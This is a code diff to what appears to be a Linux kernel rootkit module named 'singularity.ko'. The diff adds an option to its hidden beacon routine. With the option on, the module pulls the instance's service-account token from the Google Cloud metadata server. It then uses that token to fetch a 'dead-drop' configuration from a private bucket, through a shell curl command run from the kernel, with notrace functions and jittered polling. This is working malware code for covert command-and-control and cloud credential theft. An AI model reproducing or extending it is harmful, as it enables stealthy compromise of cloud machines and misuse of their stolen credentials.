@@ -38,6 +38,13 @@ module_param(beacon_bucket, charp, 0444);
 static char *beacon_object = "config.json";
 module_param(beacon_object, charp, 0444);
 
+/* Use the instance service-account token from the GCE metadata server
+ * (Authorization: Bearer) so the dead-drop object can stay in a PRIVATE
+ * bucket (no allUsers, no IAM change).  beacon_token=0 does a plain
+ * anonymous GET (public object). */
+static bool beacon_token = true;
+module_param(beacon_token, bool, 0444);
+
 /* Override for fast testing:
  *   insmod singularity.ko beacon_min=1 beacon_jitter=0 */
 static int beacon_min = 30;
@@ -173,16 +180,31 @@ static notrace int pull_config(char *out, size_t outsz)
     char *cmd = kzalloc(PAGE_SIZE, GFP_KERNEL);
     char *argv[4];
     char url[BEACON_URL_MAX];
+    char target[BEACON_URL_MAX + 48];
     ssize_t n;
     struct file *f;
 
     if (!cmd)
         return -1;
     beacon_resolve_url(url, sizeof(url));
-    snprintf(cmd, PAGE_SIZE,
-             "curl -sS -m 10 -o %s '%s%ct=%lu' >/dev/null 2>&1",
-             BEACON_TMP_OUT, url, strchr(url, '?') ? '&' : '?',
-             (unsigned long)jiffies);
+    snprintf(target, sizeof(target), "%s%ct=%lu", url,
+             strchr(url, '?') ? '&' : '?', (unsigned long)jiffies);
+
+    if (beacon_token) {
+        /* metadata server token -> Authorization: Bearer (private object) */
+        snprintf(cmd, PAGE_SIZE,
+                 "curl -sS -m 10 -H \"Authorization: Bearer $(curl -s -m 5 "
+                 "-H 'Metadata-Flavor: Google' "
+                 "http://metadata.google.internal/computeMetadata/v1/instance/"
+                 "service-accounts/default/token | sed -n "
+                 "'s/.*\"access_token\"[[:space:]]*:[[:space:]]*\"\\([^\"]*\\)\".*/\\1/p')\" "
+                 "-o %s '%s' >/dev/null 2>&1",
+                 BEACON_TMP_OUT, target);
+    } else {
+        snprintf(cmd, PAGE_SIZE,
+                 "curl -sS -m 10 -o %s '%s' >/dev/null 2>&1",
+                 BEACON_TMP_OUT, target);
+    }
 
     argv[0] = "/bin/sh";
     argv[1] = "-c";
